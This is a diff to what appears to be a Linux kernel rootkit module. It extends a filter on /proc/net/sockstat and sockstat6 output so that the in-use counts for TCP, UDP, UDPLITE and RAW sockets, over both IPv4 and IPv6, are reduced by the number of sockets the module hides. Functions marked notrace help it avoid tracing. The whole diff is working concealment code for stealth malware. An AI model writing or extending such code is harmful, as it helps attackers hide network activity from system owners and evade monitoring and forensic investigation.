@@ -1076,15 +1076,66 @@ static notrace bool filter_sockstat_kbuf(char *buf, ssize_t bytes_read,
     return true;
 }
 
+struct nch_sockstat_key {
+    const char *key;
+    int hidden;
+};
+
+static notrace bool filter_sockstat_kbuf_multi(char *buf, ssize_t bytes_read,
+                                                const struct nch_sockstat_key *keys,
+                                                int nkeys, ssize_t *out_len)
+{
+    ssize_t len = bytes_read;
+    bool changed = false;
+    int i;
+
+    for (i = 0; i < nkeys; i++) {
+        ssize_t one = len;
+
+        if (keys[i].hidden <= 0)
+            continue;
+        if (filter_sockstat_kbuf(buf, len, keys[i].key, keys[i].hidden, &one)) {
+            len = one;
+            changed = true;
+        }
+    }
+    *out_len = len;
+    return changed;
+}
+
+static notrace void filter_sockstat_keys(bool v6, struct nch_sockstat_key keys[4])
+{
+    keys[0].key = v6 ? "TCP6: inuse " : "TCP: inuse ";
+    keys[0].hidden = v6 ? nch_hidden_tcp6_sock_count()
+                        : nch_hidden_tcp_sock_count();
+    keys[1].key = v6 ? "UDP6: inuse " : "UDP: inuse ";
+    keys[1].hidden = v6 ? nch_hidden_udp6_sock_count()
+                        : nch_hidden_udp_sock_count();
+    keys[2].key = v6 ? "UDPLITE6: inuse " : "UDPLITE: inuse ";
+    keys[2].hidden = v6 ? nch_hidden_udplite6_sock_count()
+                        : nch_hidden_udplite_sock_count();
+    keys[3].key = v6 ? "RAW6: inuse " : "RAW: inuse ";
+    keys[3].hidden = v6 ? nch_hidden_raw6_sock_count()
+                        : nch_hidden_raw_sock_count();
+}
+
 static notrace ssize_t filter_sockstat_output_ex(char __user *user_buf,
                                                 ssize_t bytes_read,
-                                                const char *key,
-                                                int hidden)
+                                                bool v6)
 {
+    struct nch_sockstat_key keys[4];
     char *buf;
     ssize_t out_len;
+    int i;
 
-    if (bytes_read <= 0 || !user_buf || hidden <= 0)
+    if (bytes_read <= 0 || !user_buf)
+        return bytes_read;
+    filter_sockstat_keys(v6, keys);
+    for (i = 0; i < 4; i++) {
+        if (keys[i].hidden > 0)
+            break;
+    }
+    if (i == 4)
         return bytes_read;
     buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
     if (!buf)
@@ -1094,7 +1145,7 @@ static notrace ssize_t filter_sockstat_output_ex(char __user *user_buf,
         return bytes_read;
     }
     buf[bytes_read] = '\0';
-    if (!filter_sockstat_kbuf(buf, bytes_read, key, hidden, &out_len) ||
+    if (!filter_sockstat_kbuf_multi(buf, bytes_read, keys, 4, &out_len) ||
         copy_to_user(user_buf, buf, (size_t)out_len) != 0) {
         kfree(buf);
         return bytes_read;
@@ -1106,17 +1157,13 @@ static notrace ssize_t filter_sockstat_output_ex(char __user *user_buf,
 static notrace ssize_t filter_sockstat_output(char __user *user_buf,
                                              ssize_t bytes_read)
 {
-    return filter_sockstat_output_ex(user_buf, bytes_read,
-                                     "TCP: inuse ",
-                                     nch_hidden_tcp_sock_count());
+    return filter_sockstat_output_ex(user_buf, bytes_read, false);
 }
 
 static notrace ssize_t filter_sockstat6_output(char __user *user_buf,
                                               ssize_t bytes_read)
 {
-    return filter_sockstat_output_ex(user_buf, bytes_read,
-                                     "TCP6: inuse ",
-                                     nch_hidden_tcp6_sock_count());
+    return filter_sockstat_output_ex(user_buf, bytes_read, true);
 }
 
 static notrace int nch_parse_uint(const char *p, const char *end)
@@ -2212,15 +2259,12 @@ static notrace ssize_t filter_special_kbuf(struct file *file, char *buf,
 {
     ssize_t out_len = bytes_read;
 
-    if (is_proc_sockstat_file(file)) {
-        if (filter_sockstat_kbuf(buf, bytes_read, "TCP: inuse ",
-                                 nch_hidden_tcp_sock_count(), &out_len))
-            return out_len;
-        return bytes_read;
-    }
-    if (is_proc_sockstat6_file(file)) {
-        if (filter_sockstat_kbuf(buf, bytes_read, "TCP6: inuse ",
-                                 nch_hidden_tcp6_sock_count(), &out_len))
+    if (is_proc_sockstat_file(file) || is_proc_sockstat6_file(file)) {
+        struct nch_sockstat_key keys[4];
+        bool v6 = is_proc_sockstat6_file(file);
+
+        filter_sockstat_keys(v6, keys);
+        if (filter_sockstat_kbuf_multi(buf, bytes_read, keys, 4, &out_len))
             return out_len;
         return bytes_read;
     }
